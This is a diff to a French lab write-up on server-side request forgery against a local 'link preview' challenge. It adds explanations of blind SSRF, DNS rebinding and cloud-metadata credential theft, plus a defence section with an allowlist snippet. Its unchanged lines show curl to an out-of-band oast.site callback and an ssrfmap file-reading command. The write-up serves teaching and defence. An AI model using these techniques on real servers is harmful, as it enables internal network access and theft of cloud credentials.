@@ -2,9 +2,23 @@
 
 Challenge cible : **http://localhost:5005/** (Aperçu de lien). Il existe aussi un service `ssrf-internal`, **non exposé au host**, joignable uniquement depuis le réseau docker.
 
-## Comment ça marche
+## Résumé
 
-Une fonctionnalité serveur fait une requête HTTP vers une URL que TU contrôles (ici "aperçu de lien"). Le serveur a souvent accès à des ressources que toi, depuis l'extérieur, n'as pas : réseau interne, API de métadonnées cloud, services d'admin non exposés. En lui faisant demander CETTE URL-là à ta place, tu "pivotes" à travers lui.
+Une fonctionnalité serveur fait une requête HTTP vers une URL que TU contrôles (ici "aperçu de lien"). Le serveur a souvent accès à des ressources que toi, depuis l'extérieur, n'as pas : réseau interne, API de métadonnées cloud, services d'admin non exposés. En lui faisant demander CETTE URL-là à ta place, tu "pivotes" à travers lui — le serveur devient ton proxy vers son propre réseau privé.
+
+## Sous-types
+
+### SSRF basique (réponse visible)
+La réponse de la requête pivotée est renvoyée telle quelle dans la page — c'est le cas de ce challenge : le JSON du service interne apparaît directement.
+
+### SSRF aveugle (blind)
+Le serveur fait bien la requête, mais ne renvoie jamais son résultat. On confirme via le délai de réponse, ou en pointant vers un domaine qu'on contrôle (Burp Collaborator, interactsh) pour voir si une requête DNS/HTTP arrive — sans jamais lire la réponse.
+
+### DNS rebinding
+Contourne un filtre qui valide l'IP au moment de la résolution DNS : le domaine résout d'abord vers une IP publique (passe le filtre), puis, entre la validation et la requête réelle, le TTL DNS très court fait pointer le même nom vers `127.0.0.1` ou une IP interne. Nécessite un serveur DNS contrôlé par l'attaquant.
+
+### SSRF vers les métadonnées cloud
+Cible spécifiquement `169.254.169.254` (AWS/DigitalOcean/Azure) ou `metadata.google.internal` : ces endpoints, accessibles sans authentification depuis l'intérieur d'une instance cloud, renvoient souvent des identifiants temporaires (clés IAM) — un SSRF dans une app hébergée sur AWS peut ainsi mener à une prise de contrôle complète du compte cloud.
 
 ## 1. Confirmer la vulnérabilité
 
@@ -64,8 +78,18 @@ curl -s "http://localhost:5005/?url=http://TON-SOUS-DOMAINE.oast.site/"
 ssrfmap -r request.txt -p url -m readfiles
 ```
 
-## À retenir pour se défendre
+## Défense
 
-- Liste blanche stricte de domaines/IPs autorisés pour les requêtes sortantes serveur.
-- Bloquer les plages d'IP privées/loopback/link-local (`10.0.0.0/8`, `172.16.0.0/12`, `192.168.0.0/16`, `127.0.0.0/8`, `169.254.0.0/16`) au niveau réseau, pas seulement en filtrant la chaîne.
-- Désactiver les redirections automatiques, ou revalider la cible après chaque redirection.
+- Liste blanche stricte de domaines/IPs autorisés pour les requêtes sortantes serveur — la correction du challenge serait :
+
+```python
+from urllib.parse import urlparse
+ALLOWED_HOSTS = {"example.com", "wikipedia.org"}
+host = urlparse(url).hostname
+if host not in ALLOWED_HOSTS:
+    abort(400)
+```
+
+- Bloquer les plages d'IP privées/loopback/link-local (`10.0.0.0/8`, `172.16.0.0/12`, `192.168.0.0/16`, `127.0.0.0/8`, `169.254.0.0/16`) **au niveau réseau** (pare-feu sortant), pas seulement en filtrant la chaîne — ça couvre aussi les notations alternatives (hex, décimal, IPv6).
+- Désactiver les redirections HTTP automatiques, ou revalider la cible après chaque redirection (sinon un 302 contourne toute liste blanche faite une seule fois).
+- Isoler le service qui fait les requêtes sortantes dans son propre segment réseau, sans accès direct aux services internes sensibles (défense en profondeur si un contournement passe quand même).
